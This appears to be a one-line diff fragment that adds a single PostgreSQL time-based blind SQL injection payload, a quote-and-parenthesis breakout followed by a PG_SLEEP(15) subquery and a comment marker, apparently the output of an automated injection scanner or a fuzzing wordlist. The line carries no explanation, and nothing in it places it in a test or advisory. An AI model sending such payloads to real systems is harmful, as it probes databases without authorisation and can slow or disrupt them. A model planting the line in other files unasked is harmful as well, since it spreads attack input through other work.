@@ -1,0 +1,1 @@
+1UedDalsn') OR 528=(SELECT 528 FROM PG_SLEEP(15))--
